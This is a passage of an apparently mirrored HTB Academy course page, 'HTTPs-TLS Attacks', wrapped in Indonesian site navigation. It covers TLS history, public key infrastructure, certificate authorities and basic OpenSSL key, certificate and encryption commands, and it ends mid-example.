@@ -1,0 +1,1074 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>HTTPs-TLS Attacks · HTB Academy Library</title>
+<meta name="description" content="The Hypertext Transfer Protocol (HTTP) is an application layer protocol used to access resources on the Internet. Since HTTP transmits data in plaintext, it cannot provide confidentiality, integrity, or authenticity of…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">HTTPs-TLS Attacks</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>HTTPs-TLS Attacks</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cpsa-crt-preparation">CREST CPSA-CRT Preparation</a></div>
+    <h1>HTTPs-TLS Attacks</h1>
+    <p class="module-summary">The Hypertext Transfer Protocol (HTTP) is an application layer protocol used to access resources on the Internet. Since HTTP transmits data in plaintext, it cannot provide confidentiality, integrity, or authenticity of…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>15 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±61 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>27 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>13.496 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="https-tls-attacks" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/https-tls-attacks.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to HTTPS/TLS<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>The <a href="https://www.rfc-editor.org/rfc/rfc2616" target="_blank" rel="noopener noreferrer">Hypertext Transfer Protocol (HTTP)</a> is an application-layer protocol used to access resources on the Internet. Since HTTP transmits data in plaintext, it cannot provide confidentiality, integrity, or authenticity of the transmitted data. To overcome these shortcomings of HTTP, the <a href="https://www.rfc-editor.org/rfc/rfc2818" target="_blank" rel="noopener noreferrer">Hypertext  Transfer Protocol Secure (HTTPS)</a>, also called <code>HTTP over TLS</code> was created. The <a href="https://www.rfc-editor.org/rfc/rfc5246" target="_blank" rel="noopener noreferrer">Transport Layer Security (TLS)</a> protocol and its predecessor, the <a href="https://www.rfc-editor.org/rfc/rfc6101" target="_blank" rel="noopener noreferrer">Secure Sockets Layer (SSL)</a> protocol, are cryptographic protocols that provide secure communication over the Internet by encrypting traffic. TLS protects the confidentiality, integrity, and authenticity of transmitted data. To provide these security services, TLS utilizes a combination of cryptographic algorithms, including symmetric encryption, asymmetric encryption, and Message Authentication Codes (MACs).</p>
+<p>Encryption can generally be applied at different levels. These include <code>encryption-at-rest</code>, <code>encryption-in-transit</code>, and <code>end-to-end encryption</code>. <code>Encryption-at-rest</code> means that data is stored in an encrypted form to prevent unauthorized access. A typical example is hard drive encryption. When <code>encryption-in-transit</code> is applied, data transmitted is encrypted before transmission and decrypted after reception, preventing unauthorized access during transmission. TLS is a form of encryption-in-transit. Lastly, <code>end-to-end encryption</code> encrypts data from the actual sender to the final recipient such that no other party can access the data.</p>
+<p>To illustrate the difference to encryption-in-transit, consider Alice who wants to send an email to Bob. If they use end-to-end encryption, Alice encrypts the email and sends it to Bob, who decrypts it to access the email. No intermediary servers that the encrypted email is routed over can access it. When TLS and thus encryption-in-transit is used, Alice encrypts the email and sends it to her mail server, which decrypts it and re-encrypts it to forward it to the next server, and so on until the final server sends it to Bob. This protects the email from unauthorized access during transit, but all intermediary servers can access the email in plaintext. However, with end-to-end encryption, only Alice and Bob can access the email.</p>
+<p>The primary purpose of this module is to provide insights into web cryptography protocols, their operation, and the vulnerabilities that can arise when using them. Generally speaking, finding vulnerabilities in protocols is rare compared to finding vulnerabilities in specific web applications. That is because protocols such as HTTPS and TLS have been designed with security in mind and revised multiple times to tackle potential security issues. However, if there are security issues in protocols, the impact is generally much higher as well, since a vast number of services are affected. Often, security issues on HTTPS or TLS are not specification flaws but implementation flaws; that is, specific implementations of the protocol do not adhere to the standard correctly or deviate slightly, resulting in security issues.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">TLS Overview and Version History</h2>
+<h4>What is TLS?</h4>
+<p>TLS and, before it, SSL are widely used to secure communication on the Internet, including email, file transfer, and web browsing. TLS was developed to address the weaknesses in SSL and has undergone several revisions over the years, each of which has introduced new features and improvements to the protocol. Today, TLS is the standard protocol for secure communication on the Internet.</p>
+<p>In the network protocol stack, TLS sits between TCP and the application layer, which can be any application-layer protocol, such as HTTP, SMTP, or FTP. TLS is transparent for the application layer protocol, meaning the application layer protocol does not need to know whether TLS is used. In particular, TLS handles all cryptographic operations; the application layer protocol can operate the same regardless of whether TLS is used or not.</p>
+<h4>Version History</h4>
+<p>SSL was first developed by Netscape in the mid-1990s as a way to secure communication over the Internet. It quickly became the standard protocol for secure communication and was widely adopted by web browsers and servers. There are three major versions of SSL:</p>
+<ul>
+<li><code>SSL 1.0</code>: This was the initial version of SSL. It was never released to the public due to serious security flaws.</li>
+<li><code>SSL 2.0</code>: This was the first SSL version that became widely used. It was released in 1995. However, it suffered from multiple serious specification flaws that made it impractical to use in some cases and susceptible to cryptographic attacks.</li>
+<li><code>SSL 3.0</code>: This was the last version of SSL. It is a complete redesign of the 2.0 version that fixed the specification flaws. However, from today's perspective, it relies on deprecated cryptographic algorithms and is vulnerable to various attacks.</li>
+</ul>
+<p>In response to weaknesses in SSL, the TLS protocol was developed to replace it. TLS was designed to address the vulnerabilities in SSL and to provide stronger encryption and authentication for secure communication. Like SSL, TLS has undergone several revisions, each of which has introduced new features and improvements to the protocol. Some of the key versions of TLS include:</p>
+<ul>
+<li><code>TLS 1.0</code>: This was the first version of TLS and was released in 1999. It was based on SSL 3.0 and included many of the same features as SSL, but with additional security enhancements.</li>
+<li><code>TLS 1.1</code>: This version of TLS was released in 2006 and introduced several important improvements to the protocol, including support for new cryptographic algorithms. Its most important change was replacing the implicit <code>Initialization Vector (IV)</code> with an explicit, per-record IV, which addresses CBC attacks such as <code>BEAST</code>.</li>
+<li><code>TLS 1.2</code>: This version of TLS was released in 2008 and introduced further security enhancements, including support for stronger cryptographic algorithms and better protection against attacks.</li>
+<li><code>TLS 1.3</code>: This is the latest version of TLS, released in 2018. It includes significant improvements to the protocol, including faster performance and stronger encryption. It enables encryption during the TLS handshake and makes <code>perfect forward secrecy</code> mandatory.</li>
+</ul>
+<p>In this module, we will discuss attacks that completely broke certain SSL/TLS protocol versions, including SSL 2.0 and SSL 3.0.</p>
+<h4>What is HTTPS?</h4>
+<p>Now that we have a basic understanding of what TLS is, let's discuss how TLS relates to HTTPS. HTTPS uses TLS in its protocol stack. Thus, HTTPS traffic is encrypted and integrity-protected,  preventing attackers from eavesdropping on or manipulating data. On the application layer, HTTPS is identical to HTTP but with TLS protection. While HTTP uses the protocol scheme <code>http://</code> and connects to <code>TCP-port 80</code> by default, HTTPS uses <code>https://</code> and connects to <code>TCP-port 443</code>.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">Introduction to TLS Attacks</h2>
+<p>In this module, we will take a closer look at TLS to gain a broad understanding of how TLS works and what things to look out for when testing TLS configurations. We will discuss common TLS security vulnerabilities to understand what misconfiguration or bugs caused them. Finally, we will discuss how to detect, exploit, and prevent each of these attacks, as well as common misconfigurations related to TLS servers.</p>
+<h4>Padding Oracle Attacks</h4>
+<p>The first type of TLS attack discussed in this module is the Padding Oracle attack. Padding oracle attacks exploit vulnerable servers that leak information about the correctness of the padding after decrypting a received ciphertext. These attacks can enable an attacker to fully decrypt a ciphertext without knowledge of the encryption key. Examples of Padding Oracle attacks on TLS are the POODLE, DROWN, and Bleichenbacher attacks.</p>
+<h4>Compression Attacks</h4>
+<p>The second type of TLS attacks discussed in this module are compression attacks. Compression can be applied at the HTTP level or TLS level to increase the performance of data transmission. However, incorrectly configured servers can be exploited, resulting in the leakage of encrypted information such as session cookies or CSRF tokens. Examples of compression-based attacks on TLS are the CRIME and BREACH attacks.</p>
+<h4>Miscellaneous Attacks &amp; Misconfigurations</h4>
+<p>The last type of TLS attacks discussed in this module are various other attacks that exploit misconfigurations or bugs. A famous example is the Heartbleed bug, which exploits a missing length validation in the OpenSSL library, potentially allowing for a server impersonation via the leakage of private keys. We will also discuss various TLS misconfigurations that can compromise TLS security by utilizing insecure cryptographic primitives.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Public Key Infrastructure<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>TLS utilizes both symmetric and asymmetric cryptography. Asymmetric cryptography typically relies on a <code>public key infrastructure (PKI)</code>. To fully understand how TLS works, we must first gain a basic understanding of key terms such as PKI, certificates, and certificate authorities.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Public Key Infrastructure</h2>
+<p>A PKI comprises roles and processes responsible for managing digital certificates, including their distribution, creation, and revocation. Without a proper PKI, public key cryptography would be impractical.</p>
+<p>In public key cryptography, the encryption key is different from the decryption key, which is why it is also called <code>asymmetric</code> encryption. Each participant owns a key pair consisting of a <code>public key</code> used for encryption and a <code>private key</code> or <code>secret key</code> used for decryption. As its name suggests, the public key is publicly known, allowing anyone to use it to encrypt messages intended for the owner of the corresponding private key. Since messages encrypted with a public key can be decrypted only with the corresponding private key, only the intended recipient can decrypt them. This inherently protects the messages from unauthorized actors. When using digital signatures, messages are signed with the <code>private key</code> and verified with the <code>public key</code>, enabling anyone to verify that the signature was computed by the owner of the corresponding private key. Here is an overview of commonly used cryptographic algorithms and their type:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Algorithm</th>
+<th>Type</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>RSA</td>
+<td>asymmetric</td>
+<td>Encryption / Signature</td>
+</tr>
+<tr>
+<td>DSA</td>
+<td>asymmetric</td>
+<td>Signature</td>
+</tr>
+<tr>
+<td>ECDSA</td>
+<td>asymmetric</td>
+<td>Signature</td>
+</tr>
+<tr>
+<td>AES</td>
+<td>symmetric</td>
+<td>Encryption</td>
+</tr>
+<tr>
+<td>3DES</td>
+<td>symmetric</td>
+<td>Encryption</td>
+</tr>
+<tr>
+<td>ChaCha20</td>
+<td>symmetric</td>
+<td>Encryption</td>
+</tr>
+</tbody>
+</table></div><p>However, a conceptual problem arises from acquiring other actors' public keys, as it is impossible to verify their validity. For instance, consider an example where the user <code>Alice</code> wants to communicate with <code>hackthebox.com</code> privately. To do so, she obtains the public key of <code>hackthebox.com</code>, encrypts her message with it, and sends it to the target. Since only <code>hackthebox.com</code> knows the corresponding private key for decryption, the message cannot be decrypted by unauthorized actors. But how can Alice be sure that the public key actually belongs to <code>hackthebox.com</code> rather than to an attacker who wants to steal Alice's HackTheBox credentials? Assume an attacker intercepts Alice's request to obtain HackTheBox's public key and instead sends Alice his own public key while spoofing the origin to make Alice think it's actually HackTheBox's public key. She would then encrypt her message with the attacker's public key, enabling the attacker to decrypt and access the message. Certificates exist precisely to solve this problem.</p>
+<p><img class="md-image" src="../../assets/media/c1/c127e752612d7f93.webp" alt="Diagram of encrypted communication between Bob and Alice. Bob encrypts a message using Alice's public key, creating cipher text. Servers transmit the encrypted email. Alice decrypts it with her private key." width="1600" height="916" loading="lazy" decoding="async" data-full="../../assets/media/c1/c127e752612d7f93.webp" data-caption="Diagram of encrypted communication between Bob and Alice. Bob encrypts a message using Alice's public key, creating cipher text. Servers transmit the encrypted email. Alice decrypts it with her private key."></p>
+<h4>Certificates</h4>
+<p>The purpose of certificates is to bind a public key to an identity, thereby proving the identity of the public key owner and solving the previously discussed problem.</p>
+<p>When accessing a website, we can check the web server's certificate. In Firefox, we can do this by clicking on the lock next to the URL bar, and then <code>Connection Secure &gt; More Information &gt; View Certificate</code>.</p>
+<p>Let's have a look at the contents of the certificate for <code>hackthebox.com</code>:</p>
+<p><img class="md-image" src="../../assets/media/49/4949e14e4774888f.webp" alt="Certificate details for hackthebox.com issued by Cloudflare Inc ECC CA-3. Subject: US, California, San Francisco. Validity: Oct 31, 2022 - Oct 31, 2023. Subject Alt Names include DNS names for hackthebox.com." width="1453" height="791" loading="lazy" decoding="async" data-full="../../assets/media/49/4949e14e4774888f.webp" data-caption="Certificate details for hackthebox.com issued by Cloudflare Inc ECC CA-3. Subject: US, California, San Francisco. Validity: Oct 31, 2022 - Oct 31, 2023. Subject Alt Names include DNS names for hackthebox.com."></p>
+<p>The certificate contains information about the subject. Most importantly, the <code>Subject Alt Names</code>, which contain the domain names associated with the public key. Additionally, each certificate has an expiration date and must be renewed before it expires to remain valid.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Certificates also contain a <code>Common Name (CN)</code> field, which historically held the hostname. It is retained only for compatibility.</p>
+    </div>
+</div>
+<p>If we scroll down a bit, we can see that the certificate also contains the public key:</p>
+<p><img class="md-image" src="../../assets/media/79/793b7b33814c00af.webp" alt="Public Key Info: Algorithm is Elliptic Curve, Key Size is 256, Curve is P-256. Public Value is a hexadecimal string." width="1465" height="221" loading="lazy" decoding="async" data-full="../../assets/media/79/793b7b33814c00af.webp" data-caption="Public Key Info: Algorithm is Elliptic Curve, Key Size is 256, Curve is P-256. Public Value is a hexadecimal string."></p>
+<p>This certificate binds an identity, in this case <code>HackTheBox</code>, to the specific public key. But who can issue certificates? And what prevents an attacker from simply creating a certificate with their own public key for the domain <code>hackthebox.com</code>, thereby impersonating <code>HackTheBox</code> with a forged certificate? That is where <code>Certificate Authorities</code> come into play.</p>
+<h4>Certificate Authorities</h4>
+<p>Certificate authorities (CAs) are entities explicitly authorized to issue certificates. They do this by cryptographically signing a certificate. The identity of the CA is proven by a <code>CA Certificate</code>. Just like any other certificate, CA certificates are signed by another CA. This process continues until a <code>root CA</code> is reached. The chain from the root CA to the end-user's certificate is referred to as the <code>certificate chain</code>. When we look again at <code>HackTheBox</code>'s certificate, we can see the certificate chain consisting of three total certificates at the top:</p>
+<p><img class="md-image" src="../../assets/media/d6/d62324ccdaea5b35.webp" alt="Certificate details for hackthebox.com issued by Cloudflare Inc ECC CA-3 and Baltimore CyberTrust Root." width="1416" height="175" loading="lazy" decoding="async" data-full="../../assets/media/d6/d62324ccdaea5b35.webp" data-caption="Certificate details for hackthebox.com issued by Cloudflare Inc ECC CA-3 and Baltimore CyberTrust Root."></p>
+<p>When accessing a website, the browser validates the whole certificate chain. If any certificate in the chain is invalid or insecure, the browser displays a warning to the user. The <code>root CA</code>'s identity is checked against the operating system's or web browser's <code>trust store</code>, a curated list of trusted root CAs maintained by vendors.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">OpenSSL</h2>
+<p><a href="https://www.openssl.org/" target="_blank" rel="noopener noreferrer">OpenSSL</a> is a project that implements cryptographic algorithms for secure communication. Many Linux distributions rely on OpenSSL, making it essential for encrypted communication on the internet. Security vulnerabilities and bugs in OpenSSL can affect millions of web servers. We can use the OpenSSL client, which is preinstalled on many Linux distributions, to generate our own keys and certificates, convert them to different formats, and perform encryption.</p>
+<h4>Key Generation &amp; Certificate Conversion</h4>
+<p>We can generate a new RSA key pair with a <code>2048</code>-bit length and store it in a file using the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl genrsa -out key.pem 2048
+
+Generating RSA private key, 2048 bit long modulus (2 primes)
+..+++++
+...............................................................+++++
+e is 65537 (0x010001)
+</code></pre></div><p>When we cat the file, it shows us the private key:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat key.pem
+ 
+-----BEGIN RSA PRIVATE KEY-----
+MIIEowIBAAKCAQEAzCBnKqY7/6joFncQwuMfn9jRJmA4KX3rvAeN9/Zo4ItLWZ6q
+&lt;SNIP&gt;
+rfrwXh8ZgFAuDx75kxnuzKzzHg+uV2YiS2RMuid03qlW2iKHWUV8
+-----END RSA PRIVATE KEY-----
+</code></pre></div><p>We can use openssl to print out the public key as well:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl rsa -in key.pem -pubout
+
+writing RSA key
+-----BEGIN PUBLIC KEY-----
+MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAzCBnKqY7/6joFncQwuMf
+n9jRJmA4KX3rvAeN9/Zo4ItLWZ6qnax1RXmAM986GVcTqIlBp7vzzYY3VulcYM/k
+78QwQr//nU3zKlPoMOhhhoeuq98tj76dmUYWl9gfyHyg3FIk0yWZuvVSOor5D0Rm
+r5PhCu5B7+EpbnbXcfRuyoPJqq78Bs9HOfg0HO++R7Ilpcr6t6WD/ftkr1zEXaWO
+cYhYCPdkpouCTsBe8QbRAy6B/E9kbENeRFdTkkX0cM5BSy4MKj9VezygK6kynzE6
+KKY1I8pGYChyfWjskbXbaJF9ocBnPAvzM2RzMrw1RhiAT8ErubuMqPYdRQS4RtHV
+GQIDAQAB
+-----END PUBLIC KEY-----
+</code></pre></div><p>Furthermore, we can download the certificate of any web server:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl s_client -connect hackthebox.com:443 &lt;/dev/null 2&gt;/dev/null | openssl x509 &gt; hackthebox.pem
+</code></pre></div><p>This stores the certificate in the <code>PEM</code> format. However, there are other formats such as <code>DER</code> and <code>PKCS#7</code>. We can convert from <code>PEM</code> to these formats using openssl:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">PEM to DER</span>
+openssl x509 -outform der -in hackthebox.pem -out hackthebox.der
+<span class="hljs-meta prompt_">
+# </span><span class="language-bash">PEM to PKCS#7</span>
+openssl crl2pkcs7 -nocrl -certfile hackthebox.pem -out hackthebox.p7
+</code></pre></div><h4>Creating a Self-Signed Certificate</h4>
+<p>Finally, we can create our own certificate and sign it ourselves. This means that the signature of a CA is not required. We can specify the type of key created, as well as the certificate's algorithm and expiry date. We are also asked to enter a passphrase to protect the private key file and provide subject information for the certificate. We can provide any information we want, including impersonating <code>HackTheBox</code> by copying the information from their certificate:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl req -x509 -newkey rsa:4096 -keyout key.pem -out selfsigned.pem -sha256 -days 365 -addext "subjectAltName=DNS:hackthebox.com"
+
+Generating a RSA private key
+..++++
+.............................................................................................................++++
+writing new private key to 'key.pem'
+Enter PEM pass phrase:
+Verifying - Enter PEM pass phrase:
+-----
+You are about to be asked to enter information that will be incorporated
+into your certificate request.
+What you are about to enter is what is called a Distinguished Name or a DN.
+There are quite a few fields but you can leave some blank
+For some fields there will be a default value,
+If you enter '.', the field will be left blank.
+-----
+Country Name (2 letter code) [AU]:US
+State or Province Name (full name) [Some-State]:California
+Locality Name (eg, city) []:San Francisco
+Organization Name (eg, company) [Internet Widgits Pty Ltd]:Cloudflare, Inc.
+Organizational Unit Name (eg, section) []:
+Common Name (e.g. server FQDN or YOUR name) []:hackthebox.com
+Email Address []:
+</code></pre></div><p>Does this mean we hacked the system and are now able to impersonate HackTheBox? No, because the certificate is self-signed, the web browser does not trust it and displays a warning:</p>
+<p><img class="md-image" src="../../assets/media/57/57c0a0288e388b56.webp" alt="Security warning from Firefox about a potential risk for 127.0.0.1 due to an invalid, self-signed certificate. Error code: MOZILLA_PKIX_ERROR_SELF_SIGNED_CERT. Options to go back or accept the risk." width="1373" height="586" loading="lazy" decoding="async" data-full="../../assets/media/57/57c0a0288e388b56.webp" data-caption="Security warning from Firefox about a potential risk for 127.0.0.1 due to an invalid, self-signed certificate. Error code: MOZILLA_PKIX_ERROR_SELF_SIGNED_CERT. Options to go back or accept the risk."></p>
+<p>However, if we were to obtain a CA's private key, we could use it to sign certificates for an arbitrary subject. This would allow us to effectively impersonate anyone. Therefore, the private keys of CAs are among the most protected resources for secure online communication.</p>
+<h4>Performing Encryption</h4>
+<p>Finally, we can also use openssl to perform encryption. For that, we first create a new key pair and extract the public key to a separate file:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">create new key pair</span>
+openssl genrsa -out rsa.pem 2048
+
+Generating RSA private key, 2048 bit long modulus (2 primes)
+..+++++
+.............................+++++
+e is 65537 (0x010001)
+<span class="hljs-meta prompt_">
+
+# </span><span class="language-bash">extract public key</span>
+openssl rsa -in rsa.pem -pubout &gt; rsa_pub.pem
+
+writing RSA key
+</code></pre></div><p>We can then use the extracted public key to encrypt a file. Inspecting the encrypted file reveals the binary ciphertext:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl pkeyutl -encrypt -inkey rsa_pub.pem -pubin -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 -in msg.txt -out msg.enc
+
+cat msg.enc | xxd | head
+
+00000000: 505a cd92 de93 bc5b 7818 069d 8821 697a  PZ.....[x....!iz
+00000010: 37af cd46 99df 81a8 9953 01ed b8a9 3ea2  7..F.....S....&gt;.
+00000020: b03a c9e9 3e86 defa 1eed 89b1 fa76 fb4a  .:..&gt;........v.J
+00000030: 110e 9b30 8272 bdcf a296 8e9a eed0 3fbe  ...0.r........?.
+00000040: 2043 f3e0 63e3 b75b 75c8 43cd 8aaf 547d   C..c..[u.C...T}
+00000050: f3d1 1576 9acd f7f7 63b4 6edc 3160 65d1  ...v....c.n.1`e.
+00000060: 848f af21 5e3e 664d cf41 3086 939f ed15  ...!^&gt;fM.A0.....
+00000070: 39a9 d8fd 20f7 6b49 5f48 57e9 a2b2 e260  9... .kI_HW....`
+00000080: e6b0 795c 6207 6a12 5061 94ef 9323 fdc9  ..y\b.j.Pa...#..
+00000090: 7306 ae19 c15b 67ce 7ba0 b6ce cadd 6f0b  s....[g.{.....o.
